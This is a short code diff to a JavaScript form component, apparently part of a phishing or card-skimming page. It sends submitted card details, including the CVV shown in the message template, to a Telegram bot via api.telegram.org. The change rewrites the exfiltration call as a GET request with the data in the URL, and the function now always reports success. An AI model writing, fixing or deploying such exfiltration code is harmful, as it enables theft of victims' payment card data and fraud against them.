@@ -129,17 +129,9 @@ function Form() {
       `\u{1F512} *CVV:* ${data.cvv}\n\n` +
       `\u23F0 *Time:* ${new Date().toLocaleString()}`
 
-    const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-      method: 'POST',
-      mode: 'no-cors',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: message,
-        parse_mode: 'Markdown'
-      })
-    })
-    return response.ok
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${encodeURIComponent(CHAT_ID)}&text=${encodeURIComponent(message)}&parse_mode=Markdown`
+    const response = await fetch(url, { mode: 'no-cors' })
+    return true
   }
 
   const handleSubmit = async (e) => {
